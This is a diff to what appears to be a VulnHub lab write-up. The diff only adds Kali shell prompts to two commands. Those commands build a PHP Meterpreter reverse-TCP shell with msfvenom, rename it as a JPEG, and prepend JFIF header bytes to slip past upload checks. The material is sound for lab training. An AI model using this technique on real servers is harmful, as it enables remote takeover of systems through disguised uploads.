@@ -221,10 +221,10 @@ Playing with the ticket we get greeted by:
 
 
 ```
-msfvenom -p php/meterpreter/reverse_tcp LPORT=4444 LHOST=192.168.56.101 -f raw -o shell.php
+root@kali:~/vulnhub/hackaday/http-8008# msfvenom -p php/meterpreter/reverse_tcp LPORT=4444 LHOST=192.168.56.101 -f raw -o shell.php
 
 
-cp shell.php shell.jpg
+root@kali:~/vulnhub/hackaday/http-8008# cp shell.php shell.jpg
 ```
 In case the file load checks for the headers  I added  "JFIF\x00" to the beginning of the payload for good measure.
 
